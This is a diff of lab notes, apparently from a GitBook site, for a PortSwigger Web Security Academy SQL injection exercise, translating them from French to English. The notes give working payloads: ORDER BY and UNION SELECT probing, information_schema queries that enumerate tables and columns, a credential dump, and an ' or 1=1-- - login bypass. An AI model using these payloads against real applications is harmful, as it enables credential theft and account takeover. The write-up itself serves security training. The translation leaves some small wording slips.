@@ -1,42 +1,61 @@
 ---
+description: >-
+  Enumeration of Non-oracle Databases notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: database
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# Enumeration of Non-oracle Databases
 
-# Énumération de bases de données (non-Oracle)
-
-### SQL injection attack, listing the database contents on non-Oracle databases
+### SQL Injection Attack, Listing the Database Contents on Non-Oracle Databases
 
 {% embed url="https://portswigger.net/web-security/sql-injection/examining-the-database/lab-listing-database-contents-non-oracle" %}
 
 #### Contexte
 
-* Paramètre vulnérable : filtre `category` (injection via `WHERE`).
-* L’application renvoie les résultats SQL dans la réponse, permettant un `UNION`-based extraction.
+* Vulnerable parameter: `category` filter (injection via `WHERE`).
+* The application returns SQL results in the answer, allowing `UNION`-based extraction.
 
-#### Objectif
+#### Objective
 
-* Identifier le nom de la table contenant les identifiants, découvrir ses colonnes, extraire les paires `username` / `password` et se connecter en tant qu’`administrator`.
+* Identify the name of the table containing the identifiers, discover its columns, extract `username` / `password` pairs and connect as `administrator`.
 
-#### Méthodología (phases concises)
+#### Metodología (concise Phases)
 
-1.  **Déterminer le nombre de colonnes**\
-    Exemple :
+1. **Determine the number of columns**\
+Example:
 
     ```sql
     ' ORDER BY 2-- -
     ' ORDER BY 3-- -
     ```
 
-    * Incrémenter l’indice jusqu’à provoquer une erreur → connaître le nombre de colonnes pour `UNION`.
-2.  **Valider `UNION SELECT`**\
-    Exemple (2 colonnes) :
+* Increase the index until you cause an error → know the number of columns for `UNION`.
+2. **Valider `UNION SELECT`**\
+Example (2 columns):
 
     ```sql
     ' UNION SELECT '1','2'-- -
     ```
 
-    * Adapter aux N colonnes retournées (utiliser `NULL` pour colonnes non pertinentes).
-3.  **Énumérer les tables** (bases non-Oracle — `information_schema`)
+* Adapt to returned N columns (use `NULL` for irrelevant columns).
+3. ** List tables** (non-Oracle basis — `information_schema`)
 
     ```sql
     ' UNION SELECT NULL, table_name
@@ -44,8 +63,8 @@ icon: database
       WHERE table_schema = 'public'-- -
     ```
 
-    * Permet de lister tables dans le schéma `public` (Postgres/MySQL compatible).
-4. Énumérer les colonnes d’une table identifiée
+* Allows you to list tables in the `public` scheme (Postgres/MySQL compatible).
+4. List columns of an identified table
 
 ```sql
 ' UNION SELECT NULL, column_name
@@ -53,29 +72,29 @@ icon: database
   WHERE table_schema = 'public' AND table_name = 'users_arejzy'-- -
 ```
 
-* Remplacer `users_arejzy` par la table découverte.
+* Replace `users_arejzy` with the discovery table.
 
-5. Extraire le contenu (dump)
+5. Extract Content (dump)
 
-Exemple (colonnes identifiées password\_qxbwwb, username\_lidnwi) :
+Example (columns identified password\ qxbwwb, username\ lidnwi):
 
 ```sql
 ' UNION SELECT password_qxbwwb, username_lidnwi
   FROM users_arejzy-- -
 ```
 
-* Ajuster l’ordre/types de colonnes selon la requête vulnérable (utiliser `CAST`/`CONCAT`/`NULL` si besoin).
+* Adjust the order/type of columns according to the vulnerable request (use `CAST`/`CONCAT`/`NULL` if necessary).
 
 6. Bypass / login
 
-* Une fois username = administrator et son password récupérés, se connecter via la page d’authentification.
-* Alternativement, utiliser un payload d’auth bypass si la table n’est pas directement accessible (ex. username = ' or 1=1-- -), mais l’exfiltration direct est préférable pour preuve.
+* Once username = administrator and password recovered, connect via authentication page.
+* Alternatively, use a payload of auth bypass if the table is not directly accessible (e.g. username = ' or 1=1-- -), but direct exfiltration is preferable for proof.
 
-#### Résultat attendu
+#### Expected Result
 
-* Liste des noms de tables, colonnes, puis dump des credentials.
-* Connexion réussie en tant qu’`administrator` en utilisant les identifiants exfiltrés.
+* List of table names, columns, then dump credentials.
+* Successful connection as `administrator` using exfilted identifiers.
 
 #### Impact
 
-* Compromission de comptes (escalade complète si admin), exfiltration d’informations sensibles, modification/suppression de données, extorsion possible.
+* Compromise accounts (complete escalation if admin), extract sensitive information, change/deletion of data, possible extortion.
